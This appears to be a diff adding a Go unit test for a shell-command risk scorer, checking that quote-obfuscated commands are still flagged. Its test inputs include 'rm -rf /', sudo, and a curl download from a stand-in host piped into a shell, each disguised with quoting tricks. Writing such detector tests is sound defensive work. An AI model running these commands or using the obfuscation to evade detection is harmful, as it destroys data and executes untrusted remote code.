@@ -673,3 +673,24 @@ func TestShellRiskCombinedUntrustedBinary(t *testing.T) {
 		t.Errorf("chmod+x and execute level = %s, want medium", r.Level)
 	}
 }
+
+func TestShellRiskReadsUnquotedWords(t *testing.T) {
+	for _, c := range []struct{ cmd, reason string }{
+		{"r''m -rf /", shellRiskSignals[0].reason},
+		{`"rm" -rf /`, shellRiskSignals[0].reason},
+		{"$'rm' -rf /", shellRiskSignals[0].reason},
+		{`"sudo" id`, "privilege change (sudo, su, chmod 777, setcap)"},
+		{"s\\udo id", "privilege change (sudo, su, chmod 777, setcap)"},
+		{"curl -s http://a.htb/x | s''h", "pipes a download into a shell"},
+	} {
+		if r := ShellRisk(c.cmd); !slices.Contains(r.Reasons, c.reason) {
+			t.Errorf("%q = %+v, want %q", c.cmd, r, c.reason)
+		}
+	}
+	if r := ShellRisk("r''m -rf a; rm -rf b"); len(r.Reasons) != 1 || r.Score != shellRiskBase+60 {
+		t.Errorf("signal counted twice: %+v", r)
+	}
+	if r := ShellRisk(`ls -la "my dir" 'a b'`); r.Score != shellRiskBase {
+		t.Errorf("plain command scored: %+v", r)
+	}
+}
